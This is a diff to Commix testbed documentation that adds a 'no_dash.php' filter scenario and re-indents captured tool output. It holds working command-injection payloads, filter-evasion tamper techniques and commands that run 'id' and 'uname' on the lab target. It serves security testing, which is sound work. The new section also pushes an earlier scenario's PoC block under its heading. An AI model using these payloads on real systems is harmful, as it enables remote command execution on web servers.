@@ -26,6 +26,7 @@ These scenarios help demonstrate how Commix's payload crafting, tampering techni
 | 10 | [simple_stop_alphanum.php](https://github.com/commixproject/commix-testbed/blob/master/scenarios/filters/simple_stop_alphanum.php) | Blocks inputs ending with a letter or number        |
 | 11 | [simple_start_alphanum.php](https://github.com/commixproject/commix-testbed/blob/master/scenarios/filters/simple_start_alphanum.php) | Requires input to start with a letter or number; nothing after that is checked |
 | 12 | [multiple_os_commands_blacklisting.php](https://github.com/commixproject/commix-testbed/blob/master/scenarios/filters/multiple_os_commands_blacklisting.php) | Detects and blocks known command names often used in exploits |
+| 13 | [no_dash.php](https://github.com/commixproject/commix-testbed/blob/master/scenarios/filters/no_dash.php) | Rejects a bare hyphen, meant to stop flag injection - every separator and substitution syntax still passes |
 
 
 ## Contents
@@ -42,6 +43,7 @@ These scenarios help demonstrate how Commix's payload crafting, tampering techni
 - [10. simple_stop_alphanum.php](#10-simple_stop_alphanumphp)
 - [11. simple_start_alphanum.php](#11-simple_start_alphanumphp)
 - [12. multiple_os_commands_blacklisting.php](#12-multiple_os_commands_blacklistingphp)
+- [13. no_dash.php](#13-no_dashphp)
 
 ---
 
@@ -72,21 +74,21 @@ Left unrestricted, commix confirms the parameter is injectable via all four tech
 ```text
 Identified the following injection point with a total of 63 HTTP(S) requests:
 Parameter: addr (POST)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: HQWa.;echo ZCMGNK$((19+60))$(echo ZCMGNK)ZCMGNK;d.e.f
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: HQWa.;echo ZCMGNK$((19+60))$(echo ZCMGNK)ZCMGNK;d.e.f
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: HQWa.;NKP="$(echo BKNXIO)";if [ ${#NKP} -eq 6 ];then echo CGUWRD;fi;d.e.f
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: HQWa.;NKP="$(echo BKNXIO)";if [ ${#NKP} -eq 6 ];then echo CGUWRD;fi;d.e.f
 
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: HQWa.;NKP=$(echo NNGUIG);NKP1=${#NKP};sleep $((5*(6==$NKP1)));d.e.f
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: HQWa.;NKP=$(echo NNGUIG);NKP1=${#NKP};sleep $((5*(6==$NKP1)));d.e.f
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: HQWa.;echo PNUUWT >/var/www/commix-testbed.com/public_html/PNUUWT.txt;d.e.f
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: HQWa.;echo PNUUWT >/var/www/commix-testbed.com/public_html/PNUUWT.txt;d.e.f
 [22:51:50] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell: 'POSIX'
@@ -117,21 +119,21 @@ the parameter is injectable via all four techniques:
 ```text
 Identified the following injection point with a total of 301 HTTP(S) requests:
 Parameter: addr (POST)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: YEE";echo NEANOK$((93+38))$(echo NEANOK)NEANOK;"
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: YEE";echo NEANOK$((93+38))$(echo NEANOK)NEANOK;"
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: YEE";NYW="$(echo YESWVM)";if [ ${#NYW} -eq 6 ];then echo JOTTGR;fi;"
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: YEE";NYW="$(echo YESWVM)";if [ ${#NYW} -eq 6 ];then echo JOTTGR;fi;"
 
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: YEE";NYW=$(echo SJMNWG);NYW1=${#NYW};sleep $((5*(6==$NYW1)));"
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: YEE";NYW=$(echo SJMNWG);NYW1=${#NYW};sleep $((5*(6==$NYW1)));"
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: YEE";echo IOBSTB >/var/www/commix-testbed.com/public_html/IOBSTB.txt;"
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: YEE";echo IOBSTB >/var/www/commix-testbed.com/public_html/IOBSTB.txt;"
 [22:53:11] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell: 'POSIX'
@@ -162,17 +164,17 @@ the results-based, time-based, and file-based techniques (boolean-based does not
 ```text
 Identified the following injection point with a total of 66 HTTP(S) requests:
 Parameter: addr (POST)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: IYX;echo${IFS}CBKZEB$((78+63))$(echo${IFS}CBKZEB)CBKZEB;
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: IYX;echo${IFS}CBKZEB$((78+63))$(echo${IFS}CBKZEB)CBKZEB;
 
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: IYX;ERL=$(echo${IFS}HVUHJP);ERL1=${#ERL};sleep${IFS}$((5*(6==$ERL1)));
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: IYX;ERL=$(echo${IFS}HVUHJP);ERL1=${#ERL};sleep${IFS}$((5*(6==$ERL1)));
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: IYX;echo${IFS}ATXKYI${IFS}>/var/www/commix-testbed.com/public_html/ATXKYI.txt;
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: IYX;echo${IFS}ATXKYI${IFS}>/var/www/commix-testbed.com/public_html/ATXKYI.txt;
 [22:53:58] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell: 'POSIX'
@@ -204,21 +206,21 @@ characters satisfy the separator requirement without needing colon, pipe, or amp
 ```text
 Identified the following injection point with a total of 104 HTTP(S) requests:
 Parameter: addr (POST)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: ERB\necho	GSOPBF$((52+44))$(echo	GSOPBF)GSOPBF\n
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: ERB\necho	GSOPBF$((52+44))$(echo	GSOPBF)GSOPBF\n
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: ERB\nWNV="$(echo	LDXYHW)"\nif	[	${#WNV}	-eq	6	]\nthen	echo	QWUARX\nfi\n
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: ERB\nWNV="$(echo	LDXYHW)"\nif	[	${#WNV}	-eq	6	]\nthen	echo	QWUARX\nfi\n
 
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: ERB\nWNV=$(echo	FHLTDM)\nWNV1=${#WNV}\nsleep	$((5*(6==$WNV1)))\n
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: ERB\nWNV=$(echo	FHLTDM)\nWNV1=${#WNV}\nsleep	$((5*(6==$WNV1)))\n
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: ERB\necho	SQNUJZ	>/var/www/commix-testbed.com/public_html/SQNUJZ.txt\n
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: ERB\necho	SQNUJZ	>/var/www/commix-testbed.com/public_html/SQNUJZ.txt\n
 [22:50:28] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell: 'POSIX'
@@ -250,9 +252,9 @@ their own confirmation payloads, which this filter blocks:
 ```text
 Identified the following injection point with a total of 115 HTTP(S) requests:
 Parameter: addr (POST)
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: ZVP\necho	PZJIPB	>/var/www/commix-testbed.com/public_html/PZJIPB.txt\n
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: ZVP\necho	PZJIPB	>/var/www/commix-testbed.com/public_html/PZJIPB.txt\n
 [22:55:11] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell: 'POSIX'
@@ -284,9 +286,9 @@ confirmation payloads need `$`, which this filter blocks:
 ```text
 Identified the following injection point with a total of 115 HTTP(S) requests:
 Parameter: addr (POST)
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: KEX\necho	GWCYIB	>/var/www/commix-testbed.com/public_html/GWCYIB.txt\n
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: KEX\necho	GWCYIB	>/var/www/commix-testbed.com/public_html/GWCYIB.txt\n
 [22:55:31] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell: 'POSIX'
@@ -317,17 +319,17 @@ the results-based, time-based, and file-based techniques (boolean-based does not
 ```text
 Identified the following injection point with a total of 66 HTTP(S) requests:
 Parameter: addr (POST)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: GPH;echo${IFS}RVDSJI$((96+74))$(echo${IFS}RVDSJI)RVDSJI;
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: GPH;echo${IFS}RVDSJI$((96+74))$(echo${IFS}RVDSJI)RVDSJI;
 
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: GPH;MVS=$(echo${IFS}NSGBPJ);MVS1=${#MVS};sleep${IFS}$((5*(6==$MVS1)));
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: GPH;MVS=$(echo${IFS}NSGBPJ);MVS1=${#MVS};sleep${IFS}$((5*(6==$MVS1)));
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: GPH;echo${IFS}HZWLJR${IFS}>/var/www/commix-testbed.com/public_html/HZWLJR.txt;
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: GPH;echo${IFS}HZWLJR${IFS}>/var/www/commix-testbed.com/public_html/HZWLJR.txt;
 [22:56:35] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell: 'POSIX'
@@ -358,17 +360,17 @@ the results-based, time-based, and file-based techniques (boolean-based does not
 ```text
 Identified the following injection point with a total of 66 HTTP(S) requests:
 Parameter: addr (POST)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: KWU;echo${IFS}LHZPFO$((56+71))$(echo${IFS}LHZPFO)LHZPFO;
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: KWU;echo${IFS}LHZPFO$((56+71))$(echo${IFS}LHZPFO)LHZPFO;
 
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: KWU;HKV=$(echo${IFS}KAHEME);HKV1=${#HKV};sleep${IFS}$((5*(6==$HKV1)));
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: KWU;HKV=$(echo${IFS}KAHEME);HKV1=${#HKV};sleep${IFS}$((5*(6==$HKV1)));
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: KWU;echo${IFS}EJOOYE${IFS}>/var/www/commix-testbed.com/public_html/EJOOYE.txt;
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: KWU;echo${IFS}EJOOYE${IFS}>/var/www/commix-testbed.com/public_html/EJOOYE.txt;
 [22:57:26] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell: 'POSIX'
@@ -399,9 +401,9 @@ results-based technique confirms here (boolean-based, time-based, and file-based
 ```text
 Identified the following injection point with a total of 9 HTTP(S) requests:
 Parameter: addr (POST)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: XGX|echo${IFS}ULOTYX$((41+59))$(echo${IFS}ULOTYX)ULOTYX
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: XGX|echo${IFS}ULOTYX$((41+59))$(echo${IFS}ULOTYX)ULOTYX
 [22:58:07] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell: 'POSIX'
@@ -431,17 +433,17 @@ the results-based, boolean-based, and file-based techniques (time-based does not
 ```text
 Identified the following injection point with a total of 67 HTTP(S) requests:
 Parameter: addr (POST)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: LJB|echo AERYGF$((51+47))$(echo AERYGF)AERYGF
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: LJB|echo AERYGF$((51+47))$(echo AERYGF)AERYGF
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: LJB\nPUR="$(echo LEVVGS)"\nif [ ${#PUR} -eq 6 ]\nthen echo DXPHRH\nfi\n
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: LJB\nPUR="$(echo LEVVGS)"\nif [ ${#PUR} -eq 6 ]\nthen echo DXPHRH\nfi\n
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: LJB\necho AHJTJK >/var/www/commix-testbed.com/public_html/AHJTJK.txt\n
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: LJB\necho AHJTJK >/var/www/commix-testbed.com/public_html/AHJTJK.txt\n
 [22:58:40] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell: 'POSIX'
@@ -474,21 +476,21 @@ the parameter is injectable via all four techniques:
 ```text
 Identified the following injection point with a total of 63 HTTP(S) requests:
 Parameter: addr (POST)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: DHA;echo XWJODT$((76+69))$(echo XWJODT)XWJODT;
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: DHA;echo XWJODT$((76+69))$(echo XWJODT)XWJODT;
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: DHA;IJG="$(echo LHALSO)";if [ ${#IJG} -eq 6 ];then echo PAHNID;fi;
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: DHA;IJG="$(echo LHALSO)";if [ ${#IJG} -eq 6 ];then echo PAHNID;fi;
 
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: DHA;IJG=$(echo QBVYOF);IJG1=${#IJG};sleep $((5*(6==$IJG1)));
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: DHA;IJG=$(echo QBVYOF);IJG1=${#IJG};sleep $((5*(6==$IJG1)));
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: DHA;echo QMGIZG >/var/www/commix-testbed.com/public_html/QMGIZG.txt;
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: DHA;echo QMGIZG >/var/www/commix-testbed.com/public_html/QMGIZG.txt;
 [22:59:30] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell: 'POSIX'
@@ -507,6 +509,36 @@ python commix.py --url="http://commix-testbed/scenarios/filters/multiple_os_comm
 --tamper="uninitializedvariable"
 ```
 
+---
+
+#### 13. [no_dash.php](https://github.com/commixproject/commix-testbed/blob/master/scenarios/filters/no_dash.php)  
+A blind sink rejects the value outright if it contains a bare `-`, written to stop flag injection into `ping` (`--option`) rather than command chaining - every separator and both command-substitution syntaxes still pass through untouched. The harder edge is that a character blocked for what it does to one program's own argument parsing is still blocked everywhere else it appears: `-` breaks `test`'s own `-eq`/`-le`, which is what commix's own false-positive check and blind extraction are built from, reading `test 20 -eq 20` back as `test 20 eq 20` - a syntax error - on every attempt. `dashlesstest` rewrites equality as `=`/`!=` and ordering through `expr`'s own `<=`/`>=`/`<`/`>` (quoted, since unquoted they are shell redirections), none of which need a `-` of their own - scanning outward from the operator itself for the test's own boundary, since which side holds the plain number and which the longer expression is not the same from one technique's payload builder to the next.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/filters/no_dash.php" --data="addr=127.0.0.1" --tamper="dashlesstest" --os-cmd="id"
+```
+
+**PoC (verified against commix-testbed, both time-based and boolean-based confirmed):**
+
+```text
+Identified the following injection point with a total of 8 HTTP(S) requests:
+Parameter: addr (POST)
+ * Technique: Time-based
+ * Type: Blind command injection
+[info] Executing operating system command: 'id'.
+Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
+```
+
+```text
+python commix.py --url="http://commix-testbed/scenarios/filters/no_dash.php" --data="addr=127.0.0.1" --tamper="dashlesstest" --technique=b --os-cmd="uname"
+
+Parameter: addr (POST)
+ * Technique: Boolean-based
+ * Type: Blind command injection
+[info] Executing operating system command: 'uname'.
+Execution output: 'Linux'
+```
+
 **PoC (verified against `http://localhost:8081`):** The POST `addr` parameter is the injection point;
 adding `--os-cmd="id"` to the command above confirms exploitation. Left unrestricted, commix confirms
 the parameter is injectable via all four techniques:
@@ -514,21 +546,21 @@ the parameter is injectable via all four techniques:
 ```text
 Identified the following injection point with a total of 63 HTTP(S) requests:
 Parameter: addr (POST)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: ${MJ}V${MJ}O${MJ}Y;${MJ}ec${MJ}h${MJ}o ${MJ}M${MJ}S${MJ}LD${MJ}ZA$((47+86))$(${MJ}ec${MJ}h${MJ}o ${MJ}M${MJ}S${MJ}LD${MJ}ZA)${MJ}M${MJ}S${MJ}LD${MJ}ZA;
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: ${MJ}V${MJ}O${MJ}Y;${MJ}ec${MJ}h${MJ}o ${MJ}M${MJ}S${MJ}LD${MJ}ZA$((47+86))$(${MJ}ec${MJ}h${MJ}o ${MJ}M${MJ}S${MJ}LD${MJ}ZA)${MJ}M${MJ}S${MJ}LD${MJ}ZA;
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: ${MJ}V${MJ}O${MJ}Y;GXT="$(${MJ}ec${MJ}h${MJ}o ${MJ}S${MJ}F${MJ}MA${MJ}L${MJ}X)";if [ ${#GXT} -${MJ}e${MJ}q 6 ];then ${MJ}ec${MJ}h${MJ}o ${MJ}T${MJ}F${MJ}R${MJ}I${MJ}K${MJ}V;fi;
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: ${MJ}V${MJ}O${MJ}Y;GXT="$(${MJ}ec${MJ}h${MJ}o ${MJ}S${MJ}F${MJ}MA${MJ}L${MJ}X)";if [ ${#GXT} -${MJ}e${MJ}q 6 ];then ${MJ}ec${MJ}h${MJ}o ${MJ}T${MJ}F${MJ}R${MJ}I${MJ}K${MJ}V;fi;
 
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: ${MJ}V${MJ}O${MJ}Y;GXT=$(${MJ}ec${MJ}h${MJ}o ${MJ}X${MJ}R${MJ}W${MJ}H${MJ}G${MJ}X);GXT1=${#GXT};${MJ}s${MJ}l${MJ}e${MJ}e${MJ}p $((5*(6==$GXT1)));
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: ${MJ}V${MJ}O${MJ}Y;GXT=$(${MJ}ec${MJ}h${MJ}o ${MJ}X${MJ}R${MJ}W${MJ}H${MJ}G${MJ}X);GXT1=${#GXT};${MJ}s${MJ}l${MJ}e${MJ}e${MJ}p $((5*(6==$GXT1)));
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: ${MJ}V${MJ}O${MJ}Y;${MJ}ec${MJ}h${MJ}o ${MJ}G${MJ}O${MJ}H${MJ}M${MJ}ZD >/${MJ}va${MJ}r/${MJ}w${MJ}w${MJ}w/c${MJ}o${MJ}m${MJ}m${MJ}i${MJ}x-${MJ}t${MJ}e${MJ}s${MJ}tb${MJ}ed.c${MJ}o${MJ}m/${MJ}p${MJ}ub${MJ}l${MJ}ic_${MJ}h${MJ}t${MJ}m${MJ}l/${MJ}G${MJ}O${MJ}H${MJ}M${MJ}ZD.${MJ}t${MJ}x${MJ}t;
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: ${MJ}V${MJ}O${MJ}Y;${MJ}ec${MJ}h${MJ}o ${MJ}G${MJ}O${MJ}H${MJ}M${MJ}ZD >/${MJ}va${MJ}r/${MJ}w${MJ}w${MJ}w/c${MJ}o${MJ}m${MJ}m${MJ}i${MJ}x-${MJ}t${MJ}e${MJ}s${MJ}tb${MJ}ed.c${MJ}o${MJ}m/${MJ}p${MJ}ub${MJ}l${MJ}ic_${MJ}h${MJ}t${MJ}m${MJ}l/${MJ}G${MJ}O${MJ}H${MJ}M${MJ}ZD.${MJ}t${MJ}x${MJ}t;
 [23:00:24] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell: 'POSIX'
